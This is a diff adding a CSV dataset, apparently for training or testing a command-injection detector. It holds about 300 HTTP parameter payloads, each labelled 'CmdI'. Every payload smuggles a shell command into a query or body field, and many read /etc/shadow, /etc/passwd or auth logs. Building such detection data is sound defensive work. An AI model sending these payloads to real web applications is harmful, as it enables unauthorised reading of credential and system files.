@@ -1,0 +1,301 @@
+payload,label
+"{""query_params"":{""query"":""1; less /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""example.com&more /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""example.com%7C%7Ctail+%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""1;less /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""\nnl /etc/hosts""}}",CmdI
+"{""query_params"":{""name"":""file.txt; nl /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""search"":""example.com$(head /etc/os-release)""}}",CmdI
+"{""query_params"":{""id"":""1||tac /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""8.8.8.8$(cat /var/log/auth.log)""}}",CmdI
+"{""query_params"":{""id"":""%0Aless%20%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""file.txt%26nl%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""1$(cat /etc/passwd)""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""file.txt%60nl+%2Fetc%2Fhosts%60""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""1$(tail /etc/hostname)""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""test&tail -n 5 /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""test%3B%20less%20%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8&cat /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""127.0.0.1%7C%7C%20head%20%2Fproc%2Fversion""}}",CmdI
+"{""query_params"":{""file"":""file.txt%3B+less+%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""8.8.8.8\n head -n 5 /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""8.8.8.8\n less /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""127.0.0.1%0Atail%20%2Fetc%2Fhostname""}}",CmdI
+"{""query_params"":{""s"":""example.com$(tac /etc/passwd)""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""file.txt`tail /etc/issue`""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""8.8.8.8&& tail -n 5 /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""8.8.8.8|| cat /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""$(head /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""8.8.8.8%7Cless%20%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1%7C+tail+-n+5+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""8.8.8.8&tail -n 5 /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""127.0.0.1||less /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""127.0.0.1| more /etc/issue""}}",CmdI
+"{""query_params"":{""file"":""127.0.0.1\nnl /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""& less /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""8.8.8.8& tail -n 5 /etc/hosts""}}",CmdI
+"{""query_params"":{""file"":""file.txt%26%20tail%20-n%205%20%2Fproc%2Fversion""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""8.8.8.8&nl /var/log/auth.log""}}",CmdI
+"{""query_params"":{""id"":""127.0.0.1; less /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""127.0.0.1; nl /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""test%26%20tail%20-n%205%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""%7C%7Ccat%20%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""127.0.0.1;nl /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""1| cat /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""example.com`tac /etc/hosts`""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""example.com\n more /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""| head -n 5 /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""test&&less /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""file.txt; tac /etc/shadow""}}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""example.com%7C+tail+-n+5+%2Fetc%2Fshadow""}}",CmdI
+"{""query_params"":{""search"":""example.com| head -n 5 /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""`cat /etc/passwd`""}}",CmdI
+"{""query_params"":[],""body_params"":{""search"":""example.com%24%28less+%2Fvar%2Flog%2Fauth.log%29""}}",CmdI
+"{""query_params"":{""url"":""example.com%7C%7Ctac%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""file.txt`tail /etc/hosts`""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""file.txt%3Bhead+%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""1& less /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""file.txt%7C%7C%20cat%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""file.txt&&less /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8%7Ctac%20%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""%26less%20%2Fproc%2Fversion""}}",CmdI
+"{""query_params"":{""item"":""8.8.8.8\nnl /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""1`tail -n 5 /etc/passwd`""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""example.com`head /etc/hosts`""}}",CmdI
+"{""query_params"":{""q"":""1||tac /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""file.txt%26%26+cat+%2Fproc%2Fversion""}}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""test%7C%7C+nl+%2Fetc%2Fpasswd""}}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""1&cat /etc/hosts""}}",CmdI
+"{""query_params"":{""cmd"":""1&&nl /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""\n less /etc/issue""}}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""example.com\n cat /var/log/auth.log""}}",CmdI
+"{""query_params"":{""product"":""file.txt\ncat /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""test|| nl /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""test%26%26cat%20%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""8.8.8.8&tac /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""1$(tail -n 5 /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""127.0.0.1%60head+%2Fvar%2Flog%2Fauth.log%60""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""1&& tail /etc/os-release""}}",CmdI
+"{""query_params"":{""q"":""test%7C%7Ctail%20-n%205%20%2Fetc%2Fhostname""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""1\ntac /proc/version""}}",CmdI
+"{""query_params"":{""s"":""8.8.8.8%60tail%20-n%205%20%2Fetc%2Fhosts%60""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""\n more /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""%7C+nl+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""; tail /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""%26tail+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""8.8.8.8$(head -n 5 /etc/issue)""}}",CmdI
+"{""query_params"":{""username"":""file.txt%24%28head%20%2Fetc%2Fhostname%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""example.com%26tail+-n+5+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""example.com%0Ahead%20-n%205%20%2Fetc%2Fhosts""}}",CmdI
+"{""query_params"":{""search"":""example.com%24%28nl%20%2Fetc%2Fshadow%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""|| head -n 5 /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""file.txt; tac /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""127.0.0.1;head /etc/os-release""}}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""$(tail /etc/os-release)""}}",CmdI
+"{""query_params"":{""s"":""||less /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""8.8.8.8$(tac /etc/hostname)""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""test$(head /etc/shadow)""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""127.0.0.1`head -n 5 /etc/issue`""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""test&&nl /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""test%26%26nl%20%2Fetc%2Fhostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""example.com||tail -n 5 /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""file.txt&&tail /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""127.0.0.1`tail -n 5 /proc/version`""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""file.txt%0A%20nl%20%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""file.txt&&nl /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""file.txt|cat /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""1%24%28cat+%2Fetc%2Fshadow%29""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""test$(tac /etc/hosts)""}}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""127.0.0.1||head -n 5 /etc/hosts""}}",CmdI
+"{""query_params"":{""url"":""test%7C%7Chead+-n+5+%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""example.com; less /etc/issue""}}",CmdI
+"{""query_params"":{""product"":""1\n tac /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""test%26%26+less+%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""1|tail /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""1\ntail -n 5 /var/log/auth.log""}}",CmdI
+"{""query_params"":{""id"":""example.com&head -n 5 /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""1|tail /var/log/auth.log""}}",CmdI
+"{""query_params"":{""search"":""127.0.0.1%26%26%20cat%20%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""test|more /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""example.com%24%28more%20%2Fetc%2Fhostname%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""file.txt\nmore /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""127.0.0.1%3B%20head%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""8.8.8.8||less /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""8.8.8.8; tac /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""example.com;tail /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""1|| cat /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""file.txt; head /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""example.com;tac /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""127.0.0.1%3Bnl%20%2Fetc%2Fissue""}}",CmdI
+"{""query_params"":{""name"":""test\n head /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""test||nl /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""example.com%60cat+%2Fetc%2Fhosts%60""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""example.com&& head -n 5 /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""example.com`head /etc/os-release`""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""example.com; cat /proc/version""}}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""127.0.0.1&& less /etc/hosts""}}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""%26%26tac%20%2Fetc%2Fhosts""}}",CmdI
+"{""query_params"":{""query"":""test| less /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""|head -n 5 /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""%0Aless%20%2Fetc%2Fissue""}}",CmdI
+"{""query_params"":{""file"":""8.8.8.8||nl /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""file.txt$(tail /var/log/auth.log)""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""test%7C+head+-n+5+%2Fetc%2Fissue""}}",CmdI
+"{""query_params"":{""s"":""1%7Ctail%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""example.com&& head -n 5 /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""8.8.8.8\ntail -n 5 /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1%24%28less%20%2Fvar%2Flog%2Fauth.log%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""%24%28less%20%2Fetc%2Fshadow%29""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""example.com`tail -n 5 /etc/issue`""}}",CmdI
+"{""query_params"":{""query"":""|| more /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""test&tail /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""example.com\n head /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":"";head /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""file.txt%26head%20-n%205%20%2Fetc%2Fhostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""test$(tail -n 5 /etc/issue)""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""test`less /etc/hostname`""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""8.8.8.8&&more /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""file.txt;head /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""%26%26%20head%20-n%205%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""\nhead /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""file.txt`tail -n 5 /etc/issue`""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""|| tail /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""example.com& head -n 5 /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""127.0.0.1; head /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""127.0.0.1%24%28head%20%2Fetc%2Fpasswd%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""example.com||nl /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""%0A%20nl%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8%24%28tail%20%2Fetc%2Fhostname%29""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""1|tail -n 5 /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""\n head /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8`nl /etc/passwd`""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""test%7Ctac+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""8.8.8.8%0Acat+%2Fetc%2Fos-release""}}",CmdI
+"{""query_params"":[],""body_params"":{""search"":""%24%28nl%20%2Fproc%2Fversion%29""}}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""& tail /etc/hosts""}}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""%7Ctac+%2Fvar%2Flog%2Fauth.log""}}",CmdI
+"{""query_params"":{""page"":""8.8.8.8%7C%7C%20head%20%2Fetc%2Fhostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""file.txt%26%26cat%20%2Fproc%2Fversion""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""1%26more+%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""\nhead -n 5 /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""1;cat /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""test|| tail /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""127.0.0.1&& less /etc/passwd""}}",CmdI
+"{""query_params"":{""file"":""1&more /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""1%26+nl+%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""%60tail+%2Fetc%2Fhostname%60""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1%0A+tac+%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""`less /etc/hostname`""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""127.0.0.1&& tac /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""test`tail -n 5 /var/log/auth.log`""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""1; tac /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""1%26%26%20less%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""8.8.8.8; tail /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""test$(nl /etc/shadow)""}}",CmdI
+"{""query_params"":{""username"":""example.com%26cat%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""test&tail -n 5 /etc/issue""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""8.8.8.8&& tail -n 5 /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""%3B+less+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1\ncat /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""8.8.8.8%7Ctac%20%2Fetc%2Fshadow""}}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""test|tail /var/log/auth.log""}}",CmdI
+"{""query_params"":{""id"":""1%26%20head%20%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""file.txt|| tail -n 5 /etc/issue""}}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""file.txt|| tail -n 5 /etc/issue""}}",CmdI
+"{""query_params"":{""url"":""%26+nl+%2Fproc%2Fversion""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""127.0.0.1%7C%7Ctac+%2Fetc%2Fshadow""}}",CmdI
+"{""query_params"":{""url"":""test%7C%20cat%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""example.com$(tail /proc/version)""}}",CmdI
+"{""query_params"":[],""body_params"":{""message"":""test&& tail -n 5 /etc/shadow""}}",CmdI
+"{""query_params"":[],""body_params"":{""search"":""test|less /proc/version""}}",CmdI
+"{""query_params"":{""search"":""example.com| less /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""example.com%7C%7C%20tail%20-n%205%20%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""8.8.8.8%3B%20tail%20%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""1%26less%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""&head /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""test%3B+less+%2Fetc%2Fhostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""test$(head -n 5 /etc/hostname)""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""8.8.8.8$(nl /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""127.0.0.1$(head -n 5 /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""1| nl /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8&& tail /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""1\n head /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""&tac /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""test;tac /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""&tac /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""example.com%7Chead+-n+5+%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""example.com& tail /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""&tail -n 5 /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":"";nl /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""example.com%26%26more+%2Fetc%2Fpasswd""}}",CmdI
+"{""query_params"":{""cmd"":""8.8.8.8&& cat /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""test$(cat /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""file"":""127.0.0.1& nl /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""item"":""file.txt%0Atail+%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""name"":""8.8.8.8%7C%7Chead+%2Fetc%2Fissue""}}",CmdI
+"{""query_params"":{""username"":""$(head -n 5 /etc/hosts)""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""8.8.8.8%7C%7C%20cat%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""example.com|| less /etc/shadow""}}",CmdI
+"{""query_params"":{""query"":""1\n nl /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""127.0.0.1$(cat /etc/passwd)""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""8.8.8.8%26more+%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""127.0.0.1\ntac /proc/version""}}",CmdI
+"{""query_params"":{""q"":""test&&tac /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1\n tail /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""127.0.0.1$(head -n 5 /proc/version)""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""1%26tail%20%2Fetc%2Fhosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""example.com&& tail -n 5 /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""example.com%26%20tail%20%2Fetc%2Fissue""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""file.txt&cat /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""example.com| tail /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""1| tail -n 5 /etc/passwd""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""example.com||nl /etc/hostname""}}",CmdI
+"{""query_params"":{""file"":""%60cat+%2Fvar%2Flog%2Fauth.log%60""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""example.com&&more /var/log/auth.log""}}",CmdI
+"{""query_params"":{""category"":""%0Atail%20-n%205%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""1$(head /var/log/auth.log)""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""test\ntail -n 5 /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""url"":""%7C%20more%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""1%7Ctail%20%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""127.0.0.1\n more /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""test\ntail /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""test%60nl+%2Fetc%2Fhosts%60""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""file.txt|head -n 5 /etc/hostname""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""| head /var/log/auth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""page"":""test\n more /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""1%7C%7C%20head%20%2Fvar%2Flog%2Fauth.log""},""body_params"":[]}",CmdI
+"{""query_params"":{""s"":""8.8.8.8%0Anl%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""example.com%7C%7C%20tail%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""search"":""8.8.8.8||head /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""127.0.0.1%7C%20cat%20%2Fetc%2Fissue""}}",CmdI
+"{""query_params"":{""product"":""8.8.8.8| tail /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""8.8.8.8%7C%7C+less+%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""username"":""8.8.8.8|cat /etc/os-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""example.com%60tail%20%2Fetc%2Fhostname%60""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""8.8.8.8;less /proc/version""}}",CmdI
+"{""query_params"":{""id"":""file.txt`head -n 5 /etc/hostname`""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""127.0.0.1$(nl /var/log/auth.log)""},""body_params"":[]}",CmdI
+"{""query_params"":{""product"":""8.8.8.8%26%20tail%20-n%205%20%2Fproc%2Fversion""},""body_params"":[]}",CmdI
+"{""query_params"":{""query"":""test& tail /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""test||tac /etc/issue""}}",CmdI
+"{""query_params"":[],""body_params"":{""email"":""test|| nl /var/log/auth.log""}}",CmdI
+"{""query_params"":{""s"":""example.com%7C%7C%20nl%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":{""q"":""127.0.0.1%0A%20head%20-n%205%20%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""username"":""1%60tail%20-n%205%20%2Fvar%2Flog%2Fauth.log%60""}}",CmdI
+"{""query_params"":{""url"":""127.0.0.1%26+less+%2Fetc%2Fpasswd""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""q"":""example.com%3B+cat+%2Fvar%2Flog%2Fauth.log""}}",CmdI
+"{""query_params"":{""q"":""1`cat /var/log/auth.log`""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""test%26%20head%20%2Fetc%2Fshadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""name"":""file.txt%26%20head%20-n%205%20%2Fetc%2Fos-release""},""body_params"":[]}",CmdI
+"{""query_params"":{""id"":""127.0.0.1|nl /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":{""cmd"":""1; tac /etc/hosts""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""example.com\n tail /etc/os-release""}}",CmdI
+"{""query_params"":{""cmd"":""1| cat /etc/shadow""},""body_params"":[]}",CmdI
+"{""query_params"":{""ref"":""8.8.8.8&& tail /proc/version""},""body_params"":[]}",CmdI
+"{""query_params"":{""category"":""file.txt$(cat /etc/hosts)""},""body_params"":[]}",CmdI
+"{""query_params"":[],""body_params"":{""comment"":""8.8.8.8%24%28nl%20%2Fetc%2Fshadow%29""}}",CmdI
+"{""query_params"":{""query"":""127.0.0.1%0Atac%20%2Fproc%2Fversion""},""body_params"":[]}",CmdI
